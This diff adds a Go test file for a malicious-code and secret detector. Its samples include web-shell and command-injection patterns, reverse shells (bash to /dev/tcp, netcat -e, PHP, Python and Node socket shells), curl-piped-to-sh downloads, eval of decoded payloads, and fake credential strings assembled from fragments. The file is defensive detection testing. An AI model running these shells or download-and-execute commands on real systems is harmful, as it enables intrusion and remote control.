@@ -1,0 +1,168 @@
+package detect
+
+import (
+	"encoding/json"
+	"slices"
+	"strings"
+	"testing"
+)
+
+// Setiap aturan baseline diuji dengan sampel yang harus cocok dan kontrol sah yang tidak boleh cocok.
+// Nilai mirip token dirakit dari potongan agar repository tidak memuat string yang tampak seperti rahasia.
+func TestBaselineRuleSamples(t *testing.T) {
+	repeat := strings.Repeat
+	awsKey := "AK" + "IA" + repeat("Q7", 8)
+	githubToken := "gh" + "p_" + repeat("aB3", 12)
+	slackToken := "xo" + "xb-" + repeat("1234567890-", 2) + "abcdefghij"
+	stripeKey := "sk" + "_live_" + repeat("Ab1", 8)
+	googleKey := "AI" + "za" + repeat("Zy9", 11) + "ab"
+	sendgridKey := "S" + "G." + repeat("Ab", 11) + "." + repeat("Cd1", 14) + "e"
+	npmToken := "np" + "m_" + repeat("Xy2", 12)
+	jwt := "ey" + "Jhbc" + repeat("A", 8) + ".ey" + "Jzd" + repeat("B", 10) + "." + repeat("c", 12)
+	databaseURL := "post" + "gres://app:" + repeat("Sx7", 3) + "@db.internal/app"
+	pgp := "-----BEGIN PGP " + "PRIVATE KEY BLOCK-----"
+	chrChain := repeat("chr(65).", 7) + "chr(66)"
+	charCodes := "String.fromCharCode(" + strings.TrimSuffix(repeat("104,", 16), ",") + ")"
+
+	tests := []struct {
+		rule, name string
+		positive   string
+		controls   []string
+	}{
+		{"php.system-request", "a.php", "<?php system($_GET['c']);", []string{
+			"<?php $db->exec($_POST['sql']);", "<?php system('uptime');"}},
+		{"php.backtick-request", "a.php", "<?php echo `ls $_GET[d]`;", []string{
+			"<?php $q = \"SELECT `a` FROM t WHERE x='$_GET[id]' AND `b`\";"}},
+		{"php.preg-replace-eval", "a.php", "<?php preg_replace('/x/e', $r, $s);", []string{
+			"<?php preg_replace('/x/i', $r, $s);", "<?php preg_replace('/some/path', $r, $s);"}},
+		{"php.create-function-request", "a.php", "<?php $f = create_function('', $_POST['c']);", []string{
+			"<?php $f = create_function('$a', 'return $a;');"}},
+		{"php.decode-execute", "a.php", "<?php eval(base64_decode($blob));", []string{
+			"<?php $d = base64_decode($blob); echo $d;", "<?php evaluate(base64_decode($blob));"}},
+		{"php.request-callable", "a.php", "<?php $_POST['f']($_POST['a']);", []string{
+			"<?php $x = $_POST['f'] ?? ('home');", "<?php $x = $_POST['f'];"}},
+		{"php.callback-request", "a.php", "<?php call_user_func($_REQUEST['f'], 1);", []string{
+			"<?php array_map('trim', $_POST);", "<?php call_user_func([$obj, 'run'], $_POST);"}},
+		{"php.include-request", "a.php", "<?php include $_GET['page'] . '.php';", []string{
+			"<?php include __DIR__ . '/header.php';", "<?php $page = $_GET['page'];"}},
+		{"php.write-php-request", "a.php", "<?php file_put_contents('x.php', $_POST['d']);", []string{
+			"<?php file_put_contents('x.txt', $_POST['d']);", "<?php file_put_contents('x.php', $data);"}},
+		{"php.upload-to-php", "a.php", "<?php move_uploaded_file($t, $dir . 'shell.php');", []string{
+			"<?php move_uploaded_file($t, $dir . 'photo.jpg');"}},
+		{"php.reverse-shell", "a.php", "<?php $s = fsockopen($h, 4444); exec('/bin/sh -i <&3');", []string{
+			"<?php $s = fsockopen('smtp.example.test', 25);", "<?php exec('/bin/sh -c ls');"}},
+		{"php.chr-chain", "a.php", "<?php $x = " + chrChain + ";", []string{
+			"<?php $x = chr(65) . chr(66) . 'tail';"}},
+
+		{"javascript.child-process-input", "a.js", "execSync(`ls ${req.query.d}`);", []string{
+			"/^a+$/.exec(req.query.d);", "execSync('ls -l');"}},
+		{"javascript.child-process-input", "b.ts", "child_process.exec(req.body.cmd);", nil},
+		{"javascript.child-process-input", "c.js", "exec(request.body.cmd);", nil},
+		{"javascript.decode-execute", "a.js", "eval(atob(blob));", []string{
+			"const decoded = atob(blob);", "eval('1 + 1');"}},
+		{"javascript.vm-input", "a.js", "vm.runInNewContext(req.body.code);", []string{
+			"vm.runInNewContext(trustedSource);"}},
+		{"javascript.require-input", "a.js", "const m = require(req.query.name);", []string{
+			"const m = require('./local');"}},
+		{"javascript.reverse-shell", "a.js", "const sh = cp.spawn('/bin/sh', []); const c = new net.Socket();", []string{
+			"const p = cp.spawn('sh', ['build.sh']);", "const c = new net.Socket();"}},
+		{"javascript.eval-unescape", "a.js", "eval(unescape(payload));", []string{
+			"const v = unescape(payload);"}},
+		{"javascript.fromcharcode-chain", "a.js", "const s = " + charCodes + ";", []string{
+			"const s = String.fromCharCode(104, 105);"}},
+		{"javascript.packer-signature", "a.js", "eval(function(p,a,c,k,e,d){return p}", []string{
+			"function(parent, args) {}"}},
+
+		{"python.os-shell-input", "a.py", "os.system('ping ' + request.args['h'])", []string{
+			"os.system('uptime')", "os.system(sys.argv[1])"}},
+		{"python.subprocess-shell-input", "a.py", "subprocess.run(request.form['c'], shell=True)", []string{
+			"subprocess.run(['ls', request.args['d']])", "subprocess.run('uptime', shell=True)"}},
+		{"python.decode-execute", "a.py", "exec(base64.b64decode(blob))", []string{
+			"data = base64.b64decode(blob)", "exec('x = 1')"}},
+		{"python.reverse-shell", "a.py", "s = socket.socket(); s.connect((h, 4444)); os.dup2(s.fileno(), 0)", []string{
+			"s = socket.socket(); s.connect((h, 80))"}},
+		{"python.import-shell", "a.py", "__import__('os').system(cmd)", []string{
+			"__import__('json').loads(text)"}},
+
+		{"generic.reverse-shell-bash", "run.sh", "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1", []string{
+			"echo ok > /dev/tcp/203.0.113.7/80", "bash -i"}},
+		{"generic.netcat-exec", "run.sh", "nc -lvp 4444 -e /bin/sh", []string{
+			"nc -lvp 4444", "echo 'sync done'"}},
+		{"generic.download-execute", "a.py", "os.system('curl -s http://203.0.113.7/x | sh')", []string{
+			"os.system('curl -s http://203.0.113.7/x -o out')", "curl -s http://203.0.113.7/x | sh"}},
+
+		{"secret.aws-access-key-id", "creds.txt", "id=" + awsKey, []string{"id=AKIA", "id=" + awsKey[:10]}},
+		{"secret.github-token", "creds.txt", "token " + githubToken, []string{"token ghp_short"}},
+		{"secret.slack-token", "creds.txt", slackToken, []string{"xoxb-"}},
+		{"secret.stripe-live-key", "creds.txt", stripeKey, []string{"sk_test_" + repeat("Ab1", 8)}},
+		{"secret.google-api-key", "creds.txt", googleKey, []string{"AIza-short"}},
+		{"secret.sendgrid-key", "creds.txt", sendgridKey, []string{"SG.too.short"}},
+		{"secret.npm-token", "creds.txt", npmToken, []string{"npm_short"}},
+		{"secret.jwt-token", "creds.txt", jwt, []string{"eyJhbGciOiJIUzI1NiJ9"}},
+		{"secret.database-url-password", "creds.txt", databaseURL, []string{
+			"postgres://app:${DB_PASSWORD}@db.internal/app", "postgres://app@db.internal/app"}},
+		{"secret.pgp-private-key", "creds.txt", pgp, []string{"-----BEGIN PGP PUBLIC KEY BLOCK-----"}},
+
+		{"generic.encoded-literal", "a.js", "eval(atob(\"" + repeat("QUJD", 45) + "\"));", []string{
+			"const asset = \"" + repeat("QUJD", 45) + "\";"}},
+	}
+
+	covered := map[string]bool{}
+	for _, test := range tests {
+		covered[test.rule] = true
+		t.Run(test.rule+"/"+test.name, func(t *testing.T) {
+			ids := ruleIDs(analyzeFixture(t, test.name, test.positive+"\n", "text/plain"))
+			if !slices.Contains(ids, test.rule) {
+				t.Fatalf("sampel positif tidak cocok: %v", ids)
+			}
+			for _, control := range test.controls {
+				if got := ruleIDs(analyzeFixture(t, test.name, control+"\n", "text/plain")); slices.Contains(got, test.rule) {
+					t.Errorf("kontrol sah %q cocok dengan %s", control, test.rule)
+				}
+			}
+			raw, err := json.Marshal(analyzeFixture(t, test.name, test.positive+"\n", "text/plain"))
+			if err != nil || strings.Contains(string(raw), test.positive) {
+				t.Fatal("laporan memuat isi sumber")
+			}
+		})
+	}
+
+	engine, err := Default()
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, compiled := range engine.text {
+		if !covered[compiled.ID] && !strings.HasPrefix(compiled.ID, "php.dynamic") && !strings.HasPrefix(compiled.ID, "javascript.dynamic") &&
+			!strings.HasPrefix(compiled.ID, "python.dynamic") && compiled.ID != "generic.escaped-bytes" &&
+			compiled.ID != "secret.literal-credential" && compiled.ID != "secret.private-key-header" {
+			t.Errorf("aturan %s belum punya sampel uji", compiled.ID)
+		}
+	}
+}
+
+func ruleIDs(result *Result) []string {
+	var ids []string
+	for _, finding := range result.Findings {
+		ids = append(ids, finding.RuleID)
+	}
+	return ids
+}
+
+func TestBaselineSecretFindingsAreRedactedNotifications(t *testing.T) {
+	engine, err := Default()
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, compiled := range engine.text {
+		switch compiled.Kind {
+		case "secret":
+			if compiled.Action != "notify" || compiled.Category != "secret" {
+				t.Errorf("aturan rahasia %s harus notify", compiled.ID)
+			}
+		case "pattern", "obfuscation":
+			if compiled.Action != "review" {
+				t.Errorf("aturan %s tidak boleh melebihi review", compiled.ID)
+			}
+		}
+	}
+}
